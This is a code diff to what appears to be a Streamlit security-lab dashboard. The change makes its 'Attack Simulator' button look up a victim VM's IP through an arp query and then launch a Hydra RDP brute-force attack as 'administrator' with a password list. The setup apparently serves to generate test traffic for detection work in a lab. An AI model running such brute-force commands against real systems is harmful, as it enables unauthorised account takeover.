@@ -37,17 +37,28 @@ st.markdown("""
 """, unsafe_allow_html=True)
 
 # 2. Sidebar Controls
+def get_victim_ip():
+    try:
+        cmd = 'powershell -NoProfile -Command "(arp -a | Select-String \'08-00-27-ab-ac-6d\' | ForEach-Object { ($_ -split \'\\s+\')[1] })"'
+        res = subprocess.check_output(cmd, shell=True, text=True).strip()
+        if res:
+            return res.split()[0]
+    except Exception:
+        pass
+    return "192.168.8.17"
+
 with st.sidebar:
     st.title("⚙️ Operations Center")
     auto_refresh = st.checkbox("🔄 Enable Auto-Refresh (5s)", value=False)
     
     st.markdown("---")
     st.subheader("⚡ Attack Simulator")
-    st.caption("Target: win-victim-01 (192.168.100.220)")
+    current_target_ip = get_victim_ip()
+    st.caption(f"Target: win-victim-01 ({current_target_ip})")
     if st.button("🚀 Trigger RDP Brute Force", use_container_width=True, type="secondary"):
         try:
-            subprocess.Popen(["wsl", "-e", "hydra", "-l", "administrator", "-P", "/home/asus/attack/passwords.txt", "-t", "1", "-W", "1", "rdp://192.168.100.220"])
-            st.toast("⚡ Attack launched from WSL2 against 192.168.100.220!", icon="🔥")
+            subprocess.Popen(["wsl", "-e", "hydra", "-l", "administrator", "-P", "/home/asus/attack/passwords.txt", "-t", "1", "-W", "1", f"rdp://{current_target_ip}"])
+            st.toast(f"⚡ Attack launched from WSL2 against {current_target_ip}!", icon="🔥")
         except Exception as e:
             st.error(f"Failed to launch attack: {e}")
 
